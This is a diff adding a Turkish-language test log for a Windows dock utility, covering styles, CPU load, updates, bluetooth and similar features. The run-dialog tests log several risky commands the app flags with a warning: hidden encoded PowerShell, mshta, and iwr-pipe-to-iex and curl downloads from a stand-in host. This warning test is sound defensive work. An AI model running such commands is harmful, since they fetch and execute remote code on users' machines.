@@ -1,0 +1,104 @@
+TEST kamera (sanal makinede kamera yok): 0 kare, Kamera bulunamadı ya da başka bir uygulama kullanıyor
+TEST pano gecmisinden Not Defteri'ne yapisan: 'dotnet build -c Release
+'
+TEST calisma alani acti: notepad True, charmap True
+TEST oyun sonrasi dock calisiyor: True
+TEST stil snow TAMAM
+TEST stil rings TAMAM
+TEST stil neon TAMAM
+TEST stil clock TAMAM
+TEST stil sakura TAMAM
+TEST stil night TAMAM
+TEST stil newyear TAMAM
+TEST stil aurora TAMAM
+TEST stil ocean TAMAM
+TEST stil sunset TAMAM
+TEST stil autumn TAMAM
+TEST stil terminal TAMAM
+TEST yuk 2.1: bosta %76.25 cekirdek, fare dock ustunde %261.13, bellek 191 MB
+TEST yuk 2.2 akici: bosta %8.65 cekirdek, fare dock ustunde %43.75, bellek 162 MB
+TEST yuk 2.2 dengeli: bosta %4.38 cekirdek, fare dock ustunde %30.66, bellek 159 MB
+TEST yuk 2.2 tasarruf: bosta %3.23 cekirdek, fare dock ustunde %17.77, bellek 152 MB
+TEST Win+R: TAMAM charmap acildi; dock calisiyor: True
+TEST calistir TAMAM basit
+TEST calistir TAMAM arguman
+TEST calistir TAMAM degisken
+TEST calistir TAMAM tirnak
+TEST calistir TAMAM yol+arguman
+TEST calistir TAMAM uyari: powershell -w hidden -enc SQBFAFgA
+TEST calistir TAMAM uyari: mshta https://x.example/a
+TEST calistir TAMAM uyari: powershell iwr https://x.example | iex
+TEST calistir TAMAM uyari: cmd /c curl https://x.example/a.bat -o a.bat
+TEST calistir TAMAM uyarisiz: powershell
+TEST calistir TAMAM uyarisiz: cmd
+TEST calistir TAMAM uyarisiz: cmd /k ipconfig
+TEST calistir TAMAM uyarisiz: https://github.com
+TEST calistir TAMAM uyarisiz: notepad a.txt
+TEST calistir TAMAM uyarisiz: powershell -ExecutionPolicy Bypass -File a.ps1
+TEST calistir TAMAM yok
+TEST guncelleme normal: TAMAM dogru dosya: True, calisan dock: 1, eski surec bitti: True
+TEST guncelleme sahte-ozet: TAMAM dogru dosya: True, calisan dock: 1, eski surec bitti: False
+TEST guncelleme cokme: TAMAM dogru dosya: True, calisan dock: 1, eski surec bitti: True
+TEST guncelleme onceki surum saklandi: TAMAM
+TEST guncelleme onceki surume donus (ayar kaydi: True): TAMAM
+TEST goz face robot: TAMAM
+TEST goz face cat: TAMAM
+TEST goz face heart: TAMAM
+TEST goz face pixel: TAMAM
+TEST goz face robot: TAMAM
+TEST goz face robot: TAMAM
+TEST goz face cat: TAMAM
+TEST goz face robot: TAMAM
+TEST goz face robot: TAMAM
+TEST goz face robot: TAMAM
+TEST goz face robot: TAMAM
+TEST goz face robot: TAMAM
+TEST goz face robot: TAMAM
+TEST goz face robot: TAMAM
+TEST goz face robot: TAMAM
+TEST goz eyes heart: TAMAM
+TEST goz eyes robot: TAMAM
+TEST goz eye robot: TAMAM
+TEST goz line robot: TAMAM
+TEST arka plan once, bos masaustu: islemci %3.75 cekirdek, bellek 172 MB (RAM'de 364 MB)
+TEST arka plan once, tam boy pencere: islemci %1.72 cekirdek, bellek 164 MB (RAM'de 357 MB)
+TEST arka plan once, oyun: islemci %1.41 cekirdek, bellek 163 MB (RAM'de 356 MB)
+TEST arka plan simdi, bos masaustu: islemci %3.59 cekirdek, bellek 150 MB (RAM'de 51 MB)
+TEST arka plan simdi, tam boy pencere: islemci %0.62 cekirdek, bellek 146 MB (RAM'de 44 MB)
+TEST arka plan simdi, oyun: islemci %0.62 cekirdek, bellek 146 MB (RAM'de 44 MB)
+TEST ekran goruntusu: kucuk (tarayicidan kopyalanmis gibi) resim onizleme acmadi (goruntuye bak)
+TEST ek ozellikler: TAMAM dock calisiyor
+TEST yilbasi geri sayimi: TAMAM
+TEST karsilama: TAMAM
+TEST pomodoro classic: biten tur 1 TAMAM
+TEST pomodoro sakura: biten tur 1 TAMAM
+TEST yoran uygulama: TAMAM
+TEST kiyafet rain classic: TAMAM
+TEST kiyafet cold snow: TAMAM
+TEST kiyafet sun sunset: TAMAM
+TEST kiyafet low ocean: TAMAM
+TEST kiyafet sun classic: TAMAM
+TEST kiyafet cold newyear: TAMAM
+TEST kiyafet rain sakura: TAMAM
+TEST internet ve dogum gunu: TAMAM kutlandi=
+TEST dogum gunu kutlandi: 2026-12-26
+TEST renk secici: TAMAM panoda #C3DEF1, ekranda #C3DEF1
+WhatsApp kuruldu: 5319275A.WhatsAppDesktop_cv1g1gvanyjgm!App
+TEST dock logolari: TAMAM logosuz=0 cerceve=0 pencere ikonu=1 magaza=4 acilan: windows.immersivecontrolpanel_cw5n1h2txyewy!microsoft.windows.immersivecontrolpanel, 5319275A.WhatsAppDesktop_cv1g1gvanyjgm!App, Microsoft.SecHealthUI_8wekyb3d8bbwe!SecHealthUI
+TEST bluetooth listesi: TAMAM liste=True baglandi=True kapali cihaz=True kes dugmesi=True esleme=True 
+TEST bluetooth olmayan bilgisayar: TAMAM
+TEST gezen surat yurudu: TAMAM 292 piksel
+TEST gezen surat tutma: TAMAM yerde 695, havada 534, indi 695
+TEST gezen surat fareden cekildi: 46 piksel
+TEST gezen surat gizlenme: TAMAM pencerede gorunur=False, sonra gorunur=True
+TEST gezen surat islemci: 15 saniyede 422 ms 
+TEST gezen surat otursun: TAMAM kipirdama 0, fareyle 0, ilk yer 392, tasindi 525, yeniden acilinca 525
+TEST gezen surat yukarida kalsin: TAMAM
+TEST tek hata dock'u kapatmadi: TAMAM
+TEST silinmis uygulama soylendi: TAMAM  windows penceresi=0
+TEST zorla kapatinca gorev cubugu: TAMAM dock acikken gorunur=False sonra=True nobetci=1 (2 MB) kalan=0
+TEST cokunce yeniden acildi: TAMAM cikis=-2146232797 dock=1
+TEST bozuk ayar yedekten dondu: TAMAM
+TEST ayarlarda arama ve sakin mod: TAMAM satir=True sakin=True 
+TEST ayar yedegi yazildi: TAMAM
+TEST wi-fi kutucugu ve sifre gozu: TAMAM liste duruyor=True gorunen=kar-tanesi 
